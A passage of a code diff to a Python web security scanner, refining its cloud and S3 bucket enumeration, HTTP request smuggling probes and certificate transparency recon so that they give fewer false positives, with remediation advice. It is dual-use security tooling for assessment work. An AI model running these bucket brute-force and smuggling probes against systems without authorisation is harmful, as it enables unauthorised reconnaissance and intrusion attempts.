+                        "evidence": f"HTTP 200 bucket listing from {bucket_url} ({len(r.text)} bytes)",
                     })
-                elif r.status_code == 403:
+                elif r.status_code in (403, 401) and _denied:
                     # Bucket exists but private — still worth noting
                     info(f"Bucket exists (private): {bucket_url}")
                     add("cloud_bucket", {
@@ -9174,7 +9590,7 @@ def cloud_bucket_scan(url):
                         "description": f"Bucket '{variant}' exists but is not publicly readable. Verify there are no policy misconfigurations.",
                         "recommendation": "Regularly audit bucket policies. Enable object-level access logging.",
                         "url": bucket_url,
-                        "evidence": f"HTTP 403 — bucket exists at {bucket_url}",
+                        "evidence": f"HTTP {r.status_code} (cloud AccessDenied) — bucket exists at {bucket_url}",
                     })
             except Exception: pass
 
@@ -9648,6 +10064,9 @@ def s3_brute_scan(url):
 
     parsed = urlparse(url)
     domain = parsed.hostname or ""
+    if _is_ip_or_local(domain):
+        info(f"Target '{domain}' is an IP/localhost — no company name to derive bucket names, skipping")
+        _module_done("s3_brute"); return
     parts  = domain.split(".")
     company = re.sub(r"[^a-z0-9-]", "", (parts[-2] if len(parts) >= 2 else parts[0]).lower())
 
@@ -9677,9 +10096,14 @@ def s3_brute_scan(url):
         ]:
             try:
                 r = rget(s3_url_tpl, timeout=4, allow_redirects=True)
-                if r.status_code == 200:
+                _body = r.text[:4000]
+                # Only trust S3-native responses — a proxy/CDN 403 or generic 200
+                # must not be mistaken for a real bucket.
+                _is_listing = "<ListBucketResult" in _body
+                _is_s3_denied = (("AccessDenied" in _body or "<Error" in _body or "NoSuchBucket" in _body)
+                                 and ("amazonaws" in _body or "<Code>" in _body or "s3" in r.headers.get("Server", "").lower()))
+                if r.status_code == 200 and _is_listing:
                     found += 1
-                    # Try to list objects
                     files_found = re.findall(r"<Key>([^<]+)</Key>", r.text)
                     vuln(f"Open S3 bucket: {name} ({len(files_found)} objects visible)", "Critical")
                     add("s3_brute", {
@@ -9691,7 +10115,8 @@ def s3_brute_scan(url):
                         "url": s3_url_tpl,
                         "evidence": f"HTTP 200 from {s3_url_tpl} | Objects: {', '.join(files_found[:5]) if files_found else 'bucket listing visible'}",
                     })
-                elif r.status_code == 403:
+                    break
+                elif r.status_code in (403, 401) and _is_s3_denied:
                     info(f"S3 bucket exists (private): {name}")
                     add("s3_brute", {
                         "severity": "Info",
@@ -9700,9 +10125,9 @@ def s3_brute_scan(url):
                         "description": f"S3 bucket '{name}' exists but access is denied. Verify ACL is intentionally private and no other misconfigurations exist.",
                         "recommendation": "Enable S3 Block Public Access. Use least-privilege IAM policies. Enable access logging.",
                         "url": s3_url_tpl,
-                        "evidence": f"HTTP 403 from {s3_url_tpl}",
+                        "evidence": f"HTTP {r.status_code} (S3 AccessDenied) from {s3_url_tpl}",
                     })
-                break  # found on this pattern, skip next pattern for same name
+                    break
             except Exception: pass
 
     if found == 0:
@@ -14343,44 +14768,44 @@ def http_request_smuggling_scan(url):
 
     for variant, payload in tests:
         try:
-            # Send normal request first to get baseline response time
-            normal = _raw_request(
-                f"GET {path} HTTP/1.1\r\nHost: {host}\r\nConnection: close\r\n\r\n".encode(),
-                use_tls
-            )
-            baseline_len = len(normal)
+            # Baseline: a well-formed request, timed.
+            normal_req = f"GET {path} HTTP/1.1\r\nHost: {host}\r\nConnection: close\r\n\r\n".encode()
+            _t0 = time.time()
+            _ = _raw_request(normal_req, use_tls, timeout=8)
+            base_t = time.time() - _t0
 
-            # Send smuggling payload
-            resp = _raw_request(payload, use_tls)
+            # Smuggling probe, timed with a larger cap. A genuine CL.TE/TE.CL
+            # desync makes the back-end wait for a terminating chunk that never
+            # arrives, so the probe hangs far longer than a normal request.
+            _t1 = time.time()
+            resp = _raw_request(payload, use_tls, timeout=12)
+            smug_t = time.time() - _t1
 
-            # Detection heuristics:
-            # 1. Response contains "Invalid request" or 400/405 (server rejects malformed)
-            # 2. Second request gets unexpected response (smuggled prefix processed)
-            # 3. Timeout difference indicates server desync
-            signs_vulnerable = ["unrecognized method","invalid request",
-                                 "bad request","405 method not allowed"]
-            signs_timeout    = len(resp) == 0  # Connection closed unexpectedly
-            resp_l = resp.lower()
-
-            if any(s in resp_l for s in signs_vulnerable) or signs_timeout:
-                sev = "Critical"
+            # Only a large, specific time delta is treated as evidence. A plain
+            # "400 Bad Request"/"405"/closed connection is CORRECT rejection of a
+            # malformed request, NOT smuggling, so those are no longer flagged.
+            if smug_t >= 5.0 and (smug_t - base_t) > 4.0:
+                sev = "High"
                 add("http_smuggling", {
                     "type": f"HTTP Request Smuggling ({variant})",
                     "severity": sev,
+                    "confirmed": False,
                     "url": url,
                     "variant": variant,
                     "detail": (
-                        f"{variant} smuggling: server desync detected. "
-                        "Attacker can poison front-end cache, bypass ACLs, "
-                        "hijack other users' requests, or perform XSS via response splitting."),
+                        f"{variant} time-based desync indicator: the smuggling probe took "
+                        f"{smug_t:.1f}s vs a {base_t:.1f}s baseline (+{smug_t-base_t:.1f}s), which is "
+                        "consistent with the back-end waiting for a terminating chunk. "
+                        "Verify manually before reporting — timing can also be caused by load."),
                     "remediation": (
                         "1. Normalize Transfer-Encoding headers on all proxies\n"
                         "2. Reject ambiguous requests at the front-end\n"
                         "3. Use HTTP/2 end-to-end (eliminates CL/TE ambiguity)\n"
                         "4. Disable HTTP keep-alive between front-end and back-end\n"
                         "5. Configure server to reject requests with both CL and TE"),
+                    "evidence": f"baseline {base_t:.1f}s vs probe {smug_t:.1f}s (+{smug_t-base_t:.1f}s)",
                 })
-                vuln(f"HTTP Request Smuggling ({variant}) at {url}", sev)
+                vuln(f"HTTP Request Smuggling ({variant}) — time-based indicator (+{smug_t-base_t:.1f}s) at {url}", sev)
                 found = True
         except Exception:
             pass
@@ -15492,6 +15917,9 @@ def cert_transparency_recon(url):
     section("MODULE 137 — CERTIFICATE TRANSPARENCY RECON (Passive)","🔍")
     parsed = _up(url)
     host   = parsed.netloc.split(":")[0]
+    if _is_ip_or_local(host):
+        info(f"Target '{host}' is an IP/localhost — no domain for CT logs, skipping")
+        _module_done("cert_trans"); return
     parts  = host.split(".")
     domain = ".".join(parts[-2:]) if len(parts)>1 else host
     found  = False
